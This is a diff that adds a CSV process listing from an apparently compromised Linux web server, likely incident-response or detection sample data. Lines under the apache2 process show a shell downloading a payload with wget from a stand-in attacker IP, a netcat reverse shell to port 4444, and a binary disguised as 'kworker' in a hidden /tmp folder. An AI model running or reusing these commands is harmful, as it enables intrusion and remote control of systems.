@@ -1,0 +1,13 @@
+PID,PPID,COMM,UID,START,ARGS
+1,0,init,0,2024-03-01 08:00:01,/sbin/init
+2,0,kthreadd,0,2024-03-01 08:00:01,[kthreadd]
+412,1,sshd,0,2024-03-01 08:00:20,/usr/sbin/sshd -D
+530,1,apache2,0,2024-03-01 08:00:25,/usr/sbin/apache2 -k start
+544,1,mysqld,104,2024-03-01 08:00:27,/usr/sbin/mysqld
+1204,412,sshd,0,2024-03-01 09:15:40,sshd: admin [priv]
+1210,1204,bash,1000,2024-03-01 09:15:44,-bash
+1788,530,apache2,33,2024-03-01 11:42:09,/usr/sbin/apache2 -k start
+2301,1788,sh,33,2024-03-01 11:42:31,sh -c id; uname -a; wget http://203.0.113.50/k -O /tmp/.x/kworker
+2305,2301,nc,33,2024-03-01 11:43:02,nc -e /bin/sh 203.0.113.50 4444
+2310,2301,kworker,33,2024-03-01 11:43:20,/tmp/.x/kworker -c 198.51.100.23:8080
+2400,1210,vim,1000,2024-03-01 11:50:00,vim notes.txt
